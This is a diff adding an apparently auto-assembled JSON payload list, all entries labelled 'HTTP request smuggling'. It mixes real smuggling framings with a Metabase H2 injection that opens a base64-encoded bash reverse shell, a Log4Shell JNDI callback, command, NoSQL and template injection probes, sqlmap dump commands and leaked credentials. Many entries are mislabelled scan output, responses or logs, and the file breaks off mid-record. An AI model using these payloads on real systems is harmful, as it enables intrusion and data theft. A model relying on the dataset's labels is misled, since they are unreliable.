@@ -1,0 +1,332 @@
+[
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Transfer-Encoding: xchunked\nTransfer-Encoding : chunked\nTransfer-Encoding: chunked\nTransfer-Encoding: x\nTransfer-Encoding:[tab]chunked\n[space]Transfer-Encoding: chunked\nX: X[\n]Transfer-Encoding: chunked\nTransfer-Encoding\n: chunked",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST / HTTP/1.1\nHost: vulnerable-website.com\nContent-Length: 13\nTransfer-Encoding: chunked\n\n0\n\nSMUGGLED",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST / HTTP/1.1\nHost: domain.example.com\nConnection: keep-alive\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 6\nTransfer-Encoding: chunked\n\n0\n\nG",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /assets/php/search.php HTTP/1.1\n  Host: 10.10.41.240\n  User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:68.0) Gecko/20100101 Firefox/68.0\n  Accept: */*\n  Accept-Language: en-US,en;q=0.5\n  Accept-Encoding: gzip, deflate\n  Referer: http://10.10.41.240/\n  Content-Type: text/plain;charset=UTF-8\n  Content-Length: 101\n  Authorization: Basic cmFzY2FsOmxvdmU=\n  Connection: close\n\n  {\"target\":\"\\\";whoami\\n\"}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "HTTP/1.1 200 OK\nDate: Wed, 18 Sep 2019 21:24:15 GMT\nServer: Apache/2.2.22 (Ubuntu)\nLast-Modified: Mon, 24 Oct 2016 06:56:49 GMT\nETag: \"24bac-10f-53f96e55d4191\"\nAccept-Ranges: bytes\nContent-Length: 271\nVary: Accept-Encoding\nContent-Type: text/plain\nX-Pad: avoid browser bug\n\nDisallow: Hackers\nAllow: /wordpress/\n   ____\n#  /___ \\_   _  __ _  ___   __ _ _ __\n# //  / / | | |/ _` |/ _ \\ / _` | '__|\n#/ \\_/ /| |_| | (_| | (_) | (_| | |\n#\\___,_\\ \\__,_|\\__,_|\\___/ \\__,_|_|",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "cat searchform.txt\n  POST /welcome.php HTTP/1.1\n  Host: 192.168.92.180\n  User-Agent: Mozilla/5.0 (X11; Linux i686; rv:60.0) Gecko/20100101 Firefox/60.0\n  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\n  Accept-Language: en-US,en;q=0.5\n  Accept-Encoding: gzip, deflate\n  Referer: http://192.168.92.180/welcome.php\n  Content-Type: application/x-www-form-urlencoded\n  Content-Length: 11\n  Cookie: PHPSESSID=a9nbe6ikh8ugo269h3rckltqp1\n  DNT: 1\n  Connection: close\n  Upgrade-Insecure-Requests: 1\n\n  search=test\nsqlmap -r searchform.txt --dbs --batch\nsqlmap -r searchform.txt -D webapphacking --dump-all --batch",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /login HTTP/1.1\nHost: 10.10.181.49\nContent-Length: 28\nCache-Control: max-age=0\nUpgrade-Insecure-Requests: 1\nOrigin: http://10.10.181.49\nContent-Type: application/x-www-form-urlencoded\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9\nReferer: http://10.10.181.49/\nAccept-Encoding: gzip, deflate\nAccept-Language: en-US,en;q=0.9,ca;q=0.8\nConnection: close\n\nusername=test&password=test1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /save.php HTTP/1.1\nHost: threeofhearts.ctf.net:33337\nTransfer-Encoding: chunked\nContent-Length: 20\n\n0\n\nPOST /save.php?",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "death@esther:~$ nmap 10.10.12.168 -sV -sC\nStarting Nmap 7.94SVN ( https://nmap.org ) at 2025-03-02 18:30 IST\nNmap scan report for 10.10.12.168\nHost is up (0.16s latency).\nNot shown: 997 closed tcp ports (conn-refused)\nPORT     STATE SERVICE    VERSION\n22/tcp   open  ssh        OpenSSH 8.9p1 Ubuntu 3ubuntu0.4 (Ubuntu Linux; protocol 2.0)\n| ssh-hostkey:\n|   256 1b:1c:87:8a:fe:34:16:c9:f7:82:37:2b:10:8f:8b:f1 (ECDSA)\n|_  256 26:6d:17:ed:83:9e:4f:2d:f6:cd:53:17:c8:80:3d:09 (ED25519)\n80/tcp   open  http       nginx 1.18.0 (Ubuntu)\n|_http-server-header: nginx/1.18.0 (Ubuntu)\n|_http-title: Hack Smarter Security\n8080/tcp open  http-proxy\n|_http-title: Error\n| fingerprint-strings:\n|   FourOhFourRequest, HTTPOptions:\n|     HTTP/1.1 404 Not Found\n|     Connection: close\n|     Content-Length: 74\n|     Content-Type: text/html\n|     Date: Sun, 02 Mar 2025 13:01:19 GMT\n|     <html><head><title>Error</title></head><body>404 - Not Found</body></html>\n|   GenericLines, Help, Kerberos, LDAPSearchReq, LPDString, RTSPRequest, SMBProgNeg, SSLSessionReq, Socks5, TLSSessionReq, TerminalServerCookie:\n|     HTTP/1.1 400 Bad Request\n|     Content-Length: 0\n|     Connection: close\n|   GetRequest:\n|     HTTP/1.1 404 Not Found\n|     Connection: close\n|     Content-Length: 74\n|     Content-Type: text/html\n|     Date: Sun, 02 Mar 2025 13:01:18 GMT\n|_    <html><head><title>Error</title></head><body>404 - Not Found</body></html>\n1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\nNmap done: 1 IP address (1 host up) scanned in 115.03 seconds",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Authenticated\nContent-Type: api/response\nContent-Length: 38\n\nTHM{64bca0843d535fa73eecdc59d27cbe26}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "┌─[evyatar9@parrot]─[/hackthebox/Crafty/pyCraft]\n└──╼ $ python3 start.py\nEnter your username: evyatar9\nEnter your password (leave blank for offline mode):\nEnter server host or host:port (enclose IPv6 addresses in square brackets): 10.10.11.249\nConnecting in offline mode...\nConnected.\n${jndi:ldap://10.10.14.14:1389/a}\nMessage (CHAT): {\"translate\":\"chat.type.text\",\"with\":[{\"insertion\":\"evyatar9\",\"clickEvent\":{\"action\":\"suggest_command\",\"value\":\"/tell evyatar9 \"},\"hoverEvent\":{\"action\":\"show_entity\",\"contents\":{\"type\":\"minecraft:player\",\"id\":\"57d548e8-24d3-3820-9849-9e47c7e9821f\",\"name\":{\"text\":\"evyatar9\"}}},\"text\":\"evyatar9\"},\"${jndi:ldap://10.10.14.14:1389/a}\"]}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /api/baskets/internal80 HTTP/1.1\nHost: 10.10.11.224:55555\nAccept: */*\nX-Requested-With: XMLHttpRequest\nAuthorization: null\nAuthorization: CZjuTpYRvbcuwZN4NDsPg-Y8bTAFnFrO_dVPha_fl3bB\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36\nReferer: http://10.10.11.224:55555/web/baskets\nAccept-Encoding: gzip, deflate\nAccept-Language: en-GB,en-US;q=0.9,en;q=0.8\nConnection: close\nContent-Length: 142\n\n{\n  \"forward_url\": \"http://127.0.0.1:80/\",\n  \"proxy_response\": true,\n  \"insecure_tls\": false,\n  \"expand_path\": true,\n  \"capacity\": 250\n}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "HTTP/1.1 200 OK\nServer: nginx/1.18.0 (Ubuntu)\nDate: Mon, 17 Jul 2023 18:53:44 GMT\nContent-Type: application/octet-stream\nContent-Length: 460\nConnection: close\nContent-Disposition: attachment; filename=default\nLast-Modified: Sun, 04 Dec 2022 21:54:52 GMT\nCache-Control: no-cache\nETag: \"1670190892.3086803-460-3723693304\"\n\nserver {\n    listen 80;\n    return 301 http://only4you.htb$request_uri;\n}\n\nserver {\n\tlisten 80;\n\tserver_name only4you.htb;\n\n\tlocation / {\n                include proxy_params;\n                proxy_pass http://unix:/var/www/only4you.htb/only4you.sock;\n\t}\n}\n\nserver {\n\tlisten 80;\n\tserver_name beta.only4you.htb;\n\n        location / {\n                include proxy_params;\n                proxy_pass http://unix:/var/www/beta.only4you.htb/beta.sock;\n        }\n}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "HTTP/1.1 200 OK\nServer: nginx/1.18.0 (Ubuntu)\nDate: Sun, 28 May 2023 18:33:52 GMT\nContent-Type: text/csv; charset=utf-8\nContent-Length: 260\nConnection: close\nContent-Disposition: attachment; filename=superpass_export.csv\nVary: Cookie\n\nLANG=C.UTF-8 PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/snap/bin HOME=/var/www LOGNAME=www-data USER=www-data INVOCATION_ID=a173dc8e5d684617a08aecf0a2820eb3 JOURNAL_STREAM=8:32146 SYSTEMD_EXEC_PID=1071 CONFIG_PATH=/app/config_prod.json",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /api/setup/validate HTTP/1.1\nHost: data.analytical.htb\nContent-Type: application/json\nContent-Length: 812\n\n{\n    \"token\": \"249fa03d-fd94-4d5b-b94f-b4ebf3df681f\",\n    \"details\":\n    {\n        \"is_on_demand\": false,\n        \"is_full_sync\": false,\n        \"is_sample\": false,\n        \"cache_ttl\": null,\n        \"refingerprint\": false,\n        \"auto_run_queries\": true,\n        \"schedules\":\n        {},\n        \"details\":\n        {\n            \"db\": \"zip:/app/metabase.jar!/sample-database.db;MODE=MSSQLServer;TRACE_LEVEL_SYSTEM_OUT=1\\\\;CREATE TRIGGER pwnshell BEFORE SELECT ON INFORMATION_SCHEMA.TABLES AS $$//javascript\\njava.lang.Runtime.getRuntime().exec('bash -c {echo,YmFzaCAtaSA+Ji9kZXYvdGNwLzEwLjEwLjE0LjU3LzQyNDIgMD4mMQo=}|{base64,-d}|{bash,-i}')\\n$$--=x\",\n            \"advanced-options\": false,\n            \"ssl\": true\n        },\n        \"name\": \"an-sec-research-team\",\n        \"engine\": \"h2\"\n    }\n}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\nContent-Length: 643\nDate: Sat, 18 Jan 2025 21:45:51 GMT\nServer: Python/3.9 aiohttp/3.9.1\n...",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /forget-password HTTP/1.1\nHost: usage.htb\nContent-Length: 71\nCache-Control: max-age=0\nUpgrade-Insecure-Requests: 1\nOrigin: http://usage.htb\nContent-Type: application/x-www-form-urlencoded\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7\nReferer: http://usage.htb/forget-password\nAccept-Encoding: gzip, deflate, br\nAccept-Language: en-GB,en-US;q=0.9,en;q=0.8\nCookie: XSRF-TOKEN=eyJpdiI6Im5KU1k0SytnVjd6T2J6a25lekl1M1E9PSIsInZhbHVlIjoiVjNST3dDWlZnaUM4M2FEbC9JRkMxYWhaUUx0N1hYVXJGeDEwbG9DZUlCQ2VRWGRIOStCRDFRaGZuMExOVExMOThmL29XYS9sYnZSeksybm9WODlPY1MwSE05bE1lTGh2WDdCd2xqZTQ5RXE3RnhHSkZGckxDVWUzMTQiLCJtYWMiOiIwNWU3OTcwMDYwMmM2OTYwM2Y0Y2U2NmI2YzI0MTEyZjM4OGQ0MDNmMTQxMmQwMTYxNjgwNmY5ZjI0NzJmMDJlIiwidGFnIjoiIn0%3D; laravel_session=eyJpdiI6IitvSWpKTHZweXkzL1d0OG96bEhscEE9PSIsInZhbHVlIjoiUWVNSjdxcFBpR3ZTZmYyUEo0R0pJQ00reWxBMFdGMktWTjFpdERlYnM2bWV0NmxBYi9hMnJhVDF2SG9tUmlHaGZzZ2ZLTmVVWUQ0L0krVFhZMWtIcStBRWNRSVRKdXFtcXVwQkMxcDkxSTNxbVZJU3RiMEVYd1gySVMiLCJtYWMiOiI2MmI3NmNjZDhkYzUyNGUyOGRlM2YxOWYxZjA2NzFlODBlMGNjZmU1OGIyODExMzMzZjljOWVkYzkyMGMzNmJiIiwidGFnIjoiIn0%3D\nConnection: keep-alive\n\n_token=4dQgVxXy4KEhghzuFeVRkslpa64dadlggGM7cbWF&email=admin%40usage.htb",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /login HTTP/1.1\nHost: dev.stocker.htb\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; rv:102.0) Gecko/20100101 Firefox/102.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nReferer: http://dev.stocker.htb/login\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 29\nOrigin: http://dev.stocker.htb\nDNT: 1\nConnection: close\nCookie: connect.sid=s%3AtN-kXpz_f7SGn9BmNv4UXCAS9LlzwTFH.O%2F7ZQoR80qCnMZ%2FqU4sT8NFvVUBkTuLpV%2F5OuAKt6Jo\nUpgrade-Insecure-Requests: 1\n\nusername=admin&password=admin",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /support HTTP/1.1\nHost: 10.10.11.8:5000\nContent-Length: 78\nCache-Control: max-age=0\nUpgrade-Insecure-Requests: 1\nOrigin: http://10.10.11.8:5000\nContent-Type: application/x-www-form-urlencoded\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36\nAccept: text/html,application/xhtml+xm,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7\nReferer: http://10.10.11.8:5000/support\nAccept-Encoding: gzip, deflate, br\nAccept-Language: en-GB,en-US;q=0.9,en;q=0.8\nCookie: is_admin=InVzZXIi.uAlmXlTvm8vyihjNaPDWnvB_Zfs\nConnection: keep-alive\n\nfname={{7*7}}&lname={{7*7}}&email=ev%40htb.local&phone={{7*7}}&message={{7*7}}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /api/login HTTP/1.1\nHost: 138.68.168.137:32704\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; rv:78.0) Gecko/20100101 Firefox/78.0\nAccept: */*\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nReferer: http://138.68.168.137:32704/\nContent-Type: application/x-www-form-urlencoded;charset=UTF-8\nOrigin: http://138.68.168.137:32704\nContent-Length: 33\nDNT: 1\nConnection: close\n\nusername[$ne]=1&password[$ne]=1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /api/v1/ HTTP/2\nHost: graphics.chal.intentsummit.org\nCookie: intent-ctf-session=2a914d13fe5006489d427bf984179053\nContent-Length: 149\nSec-Ch-Ua: \"Chromium\";v=\"95\", \";Not A Brand\";v=\"99\"\nAccept: */*\nContent-Type: application/json\nSec-Ch-Ua-Mobile: ?0\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36\nSec-Ch-Ua-Platform: \"Windows\"\nOrigin: https://graphics.chal.intentsummit.org\nSec-Fetch-Site: same-origin\nSec-Fetch-Mode: cors\nSec-Fetch-Dest: empty\nReferer: https://graphics.chal.intentsummit.org/\nAccept-Encoding: gzip, deflate\nAccept-Language: he-IL,he;q=0.9,en-US;q=0.8,en;q=0.7\n\n{\"operationName\":\"ExampleQuery\",\"variables\":{},\"query\":\"query ExampleQuery {\\n  talks {\\n    time\\n    title\\n    speaker\\n    __typename\\n  }\\n}\\n\"}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "HTTP/1.1 302 Moved Temporarily\nLocation: http://nexus.htb/\nContent-Length: 154",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST / HTTP/1.1\nHost: web2.angstromctf.com:2345\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:52.0) Gecko/20100101 Firefox/52.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nReferer: http://web2.angstromctf.com:2345/\nConnection: close\nUpgrade-Insecure-Requests: 1\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 27\n\nusername=test&password=test",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "PORT     STATE    SERVICE VERSION\n22/tcp   open     ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)\n| ssh-hostkey:\n|   2048 1e:59:05:7c:a9:58:c9:23:90:0f:75:23:82:3d:05:5f (RSA)\n|   256 48:a8:53:e7:e0:08:aa:1d:96:86:52:bb:88:56:a0:b7 (ECDSA)\n|_  256 02:1f:97:9e:3c:8e:7a:1c:7c:af:9d:5a:25:4b:b8:c8 (ED25519)\n80/tcp   open     http    Werkzeug/2.1.2 Python/3.10.3\n| fingerprint-strings:\n|   GetRequest:\n|     HTTP/1.1 200 OK\n|     Server: Werkzeug/2.1.2 Python/3.10.3\n|     Date: Sat, 21 May 2022 19:02:18 GMT\n|     Content-Type: text/html; charset=utf-8\n|     Content-Length: 5316\n|     Connection: close\n|     <html lang=\"en\">\n|     <head>\n|     <meta charset=\"UTF-8\">\n|     <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n|     <title>upcloud - Upload files for Free!</title>\n|     <script src=\"/static/vendor/jquery/jquery-3.4.1.min.js\"></script>\n|     <script src=\"/static/vendor/popper/popper.min.js\"></script>\n|     <script src=\"/static/vendor/bootstrap/js/bootstrap.min.js\"></script>\n|     <script src=\"/static/js/ie10-viewport-bug-workaround.js\"></script>\n|     <link rel=\"stylesheet\" href=\"/static/vendor/bootstrap/css/bootstrap.css\"/>\n|     <link rel=\"stylesheet\" href=\" /static/vendor/bootstrap/css/bootstrap-grid.css\"/>\n|     <link rel=\"stylesheet\" href=\" /static/vendor/bootstrap/css/bootstrap-reboot.css\"/>\n|     <link rel=\n|   HTTPOptions:\n|     HTTP/1.1 200 OK\n|     Server: Werkzeug/2.1.2 Python/3.10.3\n|_  Supported Methods: OPTIONS HEAD GET\n|_http-title: upcloud - Upload files for Free!\n3000/tcp filtered ppp",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST / HTTP/1.1\n   Host: example.com\n   Content-Length: 11\n   Hello World",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Content-Type: application/x-www-form-urlencoded\n Content-Length: 35\nTransfer-Encoding: chunked\n 0\n GET /404 HTTP/1.1\nX-Ignore: X",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "HTTP/2 302 Found\nLocation: /login\nContent-Type: text/html; charset=utf-8\nCache-Control: no-cache\nX-Frame-Options: SAMEORIGIN\nContent-Length: 3395",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST / HTTP/1.1\nHost: YOUR-LAB-ID.web-security-academy.net\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 129\nTransfer-Encoding: chunked\n\n0\n\nGET /post/next?postId=3 HTTP/1.1\nHost: anything\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 10\n\nx=1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /product/stock HTTP/1.1\nHost: af200a003758a3c805485480033006f.web-security-academy.net\nCookie: session=wddsUKKawFN8qZnb8SyEtJbdsdsdmyhRWxmQ\nUser-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:106.0) Gecko/20100101 Firefox/106.0\nAccept: */*\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nReferer: https://af200a003758a3c805485480033006f.web-security-academy.net/product?productId=1\nContent-Type: application/xml\nContent-Length: 107\nOrigin: https://af200a003758a3c805485480033006f.web-security-academy.net\nSec-Fetch-Dest: empty\nSec-Fetch-Mode: cors\nSec-Fetch-Site: same-origin\nTe: trailers\nConnection: close\n\n<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<stockCheck>\n  <productId>1</productId>\n  <storeId>1</storeId>\n</stockCheck>",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "└─╼$ sudo rlwrap nc -lvnp 1234\nlistening on [any] 1234 ...\nconnect to [10.10.14.14] from (UNKNOWN) [10.10.10.197] 55786\nPOST / HTTP/1.1\nHost: 10.10.14.14:1234\nUser-Agent: python-requests/2.23.0\nAccept-Encoding: gzip, deflate\nAccept: */*\nConnection: keep-alive\nContent-Length: 185\nContent-Type: application/x-www-form-urlencoded\n\nfirstName=Paul&lastName=Byrd&email=paulbyrd%40sneakymailer.htb&password=%5E%28%23J%40SkFv2%5B%25KhIxKk%28Ju%60hqcHl%3C%3AHt&rpassword=%5E%28%23J%40SkFv2%5B%25KhIxKk%28Ju%60hqcHl%3C%3AHt",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "$ curl -v -u 'tomcat:$3cureP4s5w0rd123!' http://10.10.10.194:8080/manager/text/list\n*   Trying 10.10.10.194:8080...\n* Connected to 10.10.10.194 (10.10.10.194) port 8080\n* Server auth using Basic with user 'tomcat'\n> GET /manager/text/list HTTP/1.1\n> Host: 10.10.10.194:8080\n> Authorization: Basic dG9tY2F0OiQzY3VyZVA0czV3MHJkMTIzIQ==\n> User-Agent: curl/8.4.0\n> Accept: */*\n>\n< HTTP/1.1 200\n< Cache-Control: private\n< Expires: Thu, 01 Jan 1970 00:00:00 GMT\n< X-Content-Type-Options: nosniff\n< Content-Type: text/plain;charset=utf-8\n< Transfer-Encoding: chunked\n< Date: Mon, 22 Jan 2024 14:54:05 GMT\n<\nOK - Listed applications for virtual host [localhost]\n/:running:0:ROOT\n/examples:running:0:/usr/share/tomcat9-examples/examples\n/host-manager:running:1:/usr/share/tomcat9-admin/host-manager\n/manager:running:0:/usr/share/tomcat9-admin/manager\n/docs:running:0:/usr/share/tomcat9-docs/docs\n* Connection #0 to host 10.10.10.194 left intact",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "$ curl -i -s -k -X $'POST' \\\n    -H $'Host: staging-order.mango.htb' -H $'User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0' -H $'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8' -H $'Accept-Language: en-US,en;q=0.5' -H $'Accept-Encoding: gzip, deflate, br' -H $'Content-Type: application/x-www-form-urlencoded' -H $'Content-Length: 48' -H $'Origin: http://staging-order.mango.htb' -H $'Connection: close' -H $'Referer: http://staging-order.mango.htb/' -H $'Upgrade-Insecure-Requests: 1' \\\n    -b $'PHPSESSID=a755nc4re30gauppba7gm5ahl6' \\\n    --data-binary $'username=admin&password[$regex]=^t.*&login=login' \\\n    $'http://staging-order.mango.htb/'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "smuggling",
+    "context": "HTTP request smuggling framing",
+    "tech": "generic",
+    "waf": "none",
